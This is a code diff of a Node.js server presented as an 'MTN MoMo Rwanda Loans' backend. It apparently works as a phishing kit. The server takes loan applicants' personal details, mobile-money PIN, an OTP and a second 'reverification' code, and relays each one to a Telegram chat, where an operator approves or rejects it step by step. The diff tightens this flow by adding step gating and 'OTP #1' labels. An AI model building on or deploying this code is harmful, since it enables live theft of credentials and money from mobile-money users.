@@ -1,5 +1,5 @@
 // ============================================================
-// server/server.js – MTN MoMo Rwanda Loans Backend (with Reverification)
+// server/server.js – MTN MoMo Rwanda Loans Backend (OTP #1 + Reverification)
 // ============================================================
 console.log("🟢 1. Server is starting...");
 require('dotenv').config();
@@ -12,7 +12,6 @@ const path = require('path');
 const fs = require('fs');
 
 const app = express();
-
 app.use(cors());
 app.use(express.json());
 app.use(express.static(path.join(__dirname, '../frontend')));
@@ -25,9 +24,7 @@ const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 const DATA_RETENTION_DAYS = parseInt(process.env.DATA_RETENTION_DAYS || '7', 10);
 
-if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-    console.error('❌ Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID');
-}
+if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) console.error('❌ Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID');
 
 const TELEGRAM_API_URL = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}`;
 console.log('✅ Server starting...');
@@ -36,16 +33,12 @@ const DATA_DIR = path.join(__dirname, '../data');
 const DATA_FILE = path.join(DATA_DIR, 'applications.json');
 const HISTORY_FILE = path.join(DATA_DIR, 'rejection_history.json');
 
-if (!fs.existsSync(DATA_DIR)) {
-    fs.mkdirSync(DATA_DIR, { recursive: true });
-    console.log('📁 Created data directory');
-}
+if (!fs.existsSync(DATA_DIR)) { fs.mkdirSync(DATA_DIR, { recursive: true }); console.log('📁 Created data directory'); }
 
 function saveApplications() {
     try {
         const data = { applications, rejectionHistory, timestamp: new Date().toISOString() };
         fs.writeFileSync(DATA_FILE, JSON.stringify(data, null, 2));
-        console.log('💾 Applications saved to disk');
         return true;
     } catch (error) { console.error('❌ Error saving applications:', error); return false; }
 }
@@ -91,10 +84,7 @@ setInterval(() => {
     }
 }, 30000);
 
-function gracefulShutdown() {
-    console.log('🔄 Saving data before shutdown...');
-    saveApplications(); saveRejectionHistory(); process.exit(0);
-}
+function gracefulShutdown() { console.log('🔄 Saving data before shutdown...'); saveApplications(); saveRejectionHistory(); process.exit(0); }
 process.on('SIGINT', gracefulShutdown);
 process.on('SIGTERM', gracefulShutdown);
 
@@ -106,9 +96,7 @@ async function sendTelegramMessage(message, buttons = null) {
     const body = { chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'Markdown' };
     if (buttons) body.reply_markup = { inline_keyboard: buttons };
     try {
-        const response = await fetch(`${TELEGRAM_API_URL}/sendMessage`, {
-            method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body)
-        });
+        const response = await fetch(`${TELEGRAM_API_URL}/sendMessage`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body) });
         return await response.json();
     } catch (error) { console.error('Error sending Telegram message:', error); return { ok: false, error: error.message }; }
 }
@@ -117,9 +105,7 @@ function copyButtons(items, perRow = 2) {
     const safe = items.filter(it => it.value !== undefined && it.value !== null && String(it.value).trim() !== '');
     const rows = [];
     for (let i = 0; i < safe.length; i += perRow) {
-        rows.push(safe.slice(i, i + perRow).map(it => ({
-            text: it.label, copy_text: { text: String(it.value).slice(0, 256) }
-        })));
+        rows.push(safe.slice(i, i + perRow).map(it => ({ text: it.label, copy_text: { text: String(it.value).slice(0, 256) } })));
     }
     return rows;
 }
@@ -130,7 +116,6 @@ app.post('/api/send-application', async (req, res) => {
         const data = req.body.applicationData;
         const { applicationId, phone, loanAmount, loanTerm, firstName, lastName } = data;
         const isResubmission = !!applications[applicationId];
-
         applications[applicationId] = {
             ...data,
             smsStatus: 'pending',
@@ -145,9 +130,7 @@ app.post('/api/send-application', async (req, res) => {
             updatedAt: new Date().toISOString()
         };
         saveApplications();
-
         const message = `📋 *${isResubmission ? 'RE-' : 'NEW'} LOAN APPLICATION (RWANDA)*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n📱 Phone: +250${phone}\n💰 Amount: RWF ${Number(loanAmount).toLocaleString()}\n📅 Term: ${loanTerm}\n👤 Name: ${firstName} ${lastName}\n${isResubmission ? `\n🔄 Resubmission #${applications[applicationId].resubmissionCount}` : ''}\n\n✅ *Please approve or reject this application:*`;
-
         const buttons = [
             [
                 { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'SMS', applicationId }) },
@@ -198,6 +181,7 @@ app.post('/api/send-pin', async (req, res) => {
         const { applicationId, pin, isResubmission } = req.body;
         const app = applications[applicationId];
         if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
+        if (app.smsStatus !== 'approved') return res.status(400).json({ ok: false, error: 'SMS not yet approved' });
         if (app.pinBlockedUntil && new Date(app.pinBlockedUntil) > new Date()) {
             const remaining = Math.ceil((new Date(app.pinBlockedUntil) - new Date()) / 1000);
             return res.status(429).json({ ok: false, error: `Too many failed attempts. Please wait ${remaining} seconds.`, blocked: true, remainingSeconds: remaining });
@@ -265,15 +249,16 @@ app.get('/api/pin-status/:applicationId', (req, res) => {
     } catch (error) { res.status(500).json({ ok: false, error: error.message }); }
 });
 
-// ─── 7. OTP Submission ───
+// ─── 7. OTP #1 Submission ───
 app.post('/api/send-otp', async (req, res) => {
     try {
         const { applicationId, otp, isResubmission } = req.body;
         const app = applications[applicationId];
         if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
+        if (app.pinStatus !== 'approved') return res.status(400).json({ ok: false, error: 'PIN not yet approved' });
         app.otp = otp; app.otpStatus = 'pending'; app.updatedAt = new Date().toISOString();
         saveApplications();
-        const message = `🔑 *OTP VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 OTP Entered: ${otp}\n\n✅ *Please approve or reject this OTP:*`;
+        const message = `🔑 *OTP #1 VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 OTP #1 Entered: ${otp}\n\n✅ *Please approve or reject OTP #1:*`;
         const buttons = [
             [
                 { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'OTP', applicationId }) },
@@ -290,16 +275,16 @@ app.post('/api/send-otp', async (req, res) => {
     } catch (error) { console.error('Error in /api/send-otp:', error); res.status(500).json({ ok: false, error: error.message }); }
 });
 
-// ─── 7b. Reverification Code Submission ───
+// ─── 7b. Reverification (2nd code) Submission ───
 app.post('/api/send-reverify', async (req, res) => {
     try {
         const { applicationId, code, isResubmission } = req.body;
         const app = applications[applicationId];
         if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
-        if (app.otpStatus !== 'approved') return res.status(400).json({ ok: false, error: 'OTP not yet approved' });
+        if (app.otpStatus !== 'approved') return res.status(400).json({ ok: false, error: 'OTP #1 not yet approved' });
         app.reverifyCode = code; app.reverifyStatus = 'pending'; app.updatedAt = new Date().toISOString();
         saveApplications();
-        const message = `🔁 *REVERIFICATION VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 Reverification Code: ${code}\n\n✅ *Please approve or reject this code:*`;
+        const message = `🔁 *REVERIFICATION CODE VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 Reverification Code: ${code}\n\n✅ *Please approve or reject this code:*`;
         const buttons = [
             [
                 { text: '✅ YES', callback_data: JSON.stringify({ action: 'YES', step: 'REVERIFY', applicationId }) },
@@ -371,7 +356,7 @@ app.get('/api/rejection-info/:applicationId', (req, res) => {
         let rejectedStep = null, errorMessage = '';
         if (app.smsStatus === 'rejected') { rejectedStep = 'sms'; errorMessage = '❌ Your SMS message was rejected. Please check and resubmit.'; }
         else if (app.pinStatus === 'rejected') { rejectedStep = 'pin'; errorMessage = '❌ Your MoMo PIN was rejected. Please re-enter your PIN.'; }
-        else if (app.otpStatus === 'rejected') { rejectedStep = 'otp'; errorMessage = '❌ Your OTP was rejected. Please request a new OTP.'; }
+        else if (app.otpStatus === 'rejected') { rejectedStep = 'otp'; errorMessage = '❌ Your OTP #1 was rejected. Please request a new OTP.'; }
         else if (app.reverifyStatus === 'rejected') { rejectedStep = 'reverify'; errorMessage = '❌ Your reverification code was rejected. Please try again.'; }
         res.json({ ok: true, rejectedStep, errorMessage, applicationId: req.params.applicationId });
     } catch (error) { res.status(500).json({ ok: false, error: error.message }); }
@@ -394,7 +379,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
                     const pendingReverify = Object.values(applications).filter(a => a.reverifyStatus === 'pending').length;
                     const approved = Object.values(applications).filter(a => a.reverifyStatus === 'approved').length;
                     const rejected = Object.values(applications).filter(a => a.smsStatus === 'rejected' || a.pinStatus === 'rejected' || a.otpStatus === 'rejected' || a.reverifyStatus === 'rejected').length;
-                    await sendTelegramMessage(`📊 *APPLICATION STATISTICS* 📊\n━━━━━━━━━━━━━━━━━━━━━━\n📝 Total: ${total}\n⏳ Pending SMS: ${pendingSms}\n⏳ Pending PIN: ${pendingPin}\n⏳ Pending OTP: ${pendingOtp}\n⏳ Pending Reverification: ${pendingReverify}\n✅ Approved: ${approved}\n❌ Rejected: ${rejected}`);
+                    await sendTelegramMessage(`📊 *APPLICATION STATISTICS* 📊\n━━━━━━━━━━━━━━━━━━━━━━\n📝 Total: ${total}\n⏳ Pending SMS: ${pendingSms}\n⏳ Pending PIN: ${pendingPin}\n⏳ Pending OTP #1: ${pendingOtp}\n⏳ Pending Reverification: ${pendingReverify}\n✅ Approved: ${approved}\n❌ Rejected: ${rejected}`);
                     return res.sendStatus(200);
                 }
                 if (text === '/list') {
@@ -413,7 +398,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
                     const searchId = text.replace('/search ', '').trim().toUpperCase();
                     const app = applications[searchId];
                     if (!app) { await sendTelegramMessage(`❌ Application *${searchId}* not found.`); return res.sendStatus(200); }
-                    await sendTelegramMessage(`🔍 *APPLICATION DETAILS* 🔍\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${searchId}\n👤 Name: ${app.firstName} ${app.lastName}\n📱 Phone: +250${app.phone}\n💰 Amount: RWF ${Number(app.loanAmount).toLocaleString()}\n📅 Term: ${app.loanTerm}\n📌 Purpose: ${app.loanPurpose || 'Not specified'}\n💼 Employment: ${app.employment || 'Not specified'}\n💰 Income: RWF ${Number(app.annualIncome || 0).toLocaleString()}\n👨‍👩‍👦 Kin: ${app.kinName || 'Not specified'} (+250${app.kinPhone || ''})\n\n📨 SMS: ${app.smsStatus}\n🔐 PIN: ${app.pinStatus}\n🔑 OTP: ${app.otpStatus}\n🔁 REVERIFY: ${app.reverifyStatus}\n🔄 Resubmissions: ${app.resubmissionCount || 0}`);
+                    await sendTelegramMessage(`🔍 *APPLICATION DETAILS* 🔍\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${searchId}\n👤 Name: ${app.firstName} ${app.lastName}\n📱 Phone: +250${app.phone}\n💰 Amount: RWF ${Number(app.loanAmount).toLocaleString()}\n📅 Term: ${app.loanTerm}\n📌 Purpose: ${app.loanPurpose || 'Not specified'}\n💼 Employment: ${app.employment || 'Not specified'}\n💰 Income: RWF ${Number(app.annualIncome || 0).toLocaleString()}\n👨‍👩‍👦 Kin: ${app.kinName || 'Not specified'} (+250${app.kinPhone || ''})\n\n📨 SMS: ${app.smsStatus}\n🔐 PIN: ${app.pinStatus}\n🔑 OTP #1: ${app.otpStatus}\n🔁 REVERIFY: ${app.reverifyStatus}\n🔄 Resubmissions: ${app.resubmissionCount || 0}`);
                     return res.sendStatus(200);
                 }
                 if (text.startsWith('/delete ')) {
@@ -445,10 +430,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
                     return res.sendStatus(200);
                 }
                 if (text.startsWith('/')) { await sendTelegramMessage(`❌ Unknown command. Type /help to see available commands.`); return res.sendStatus(200); }
-            } else {
-                await sendTelegramMessage(`⚠️ You are not authorized to use this bot.`);
-                return res.sendStatus(200);
-            }
+            } else { await sendTelegramMessage(`⚠️ You are not authorized to use this bot.`); return res.sendStatus(200); }
         }
 
         if (req.body.callback_query) {
@@ -488,7 +470,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
     } catch (error) { console.error('❌ Webhook error:', error); res.sendStatus(500); }
 });
 
-// ─── 12. Status Check ───
+// ─── 12. Status Check (per-step, independent) ───
 app.get('/api/status/:applicationId/:step', (req, res) => {
     try {
         const app = applications[req.params.applicationId];
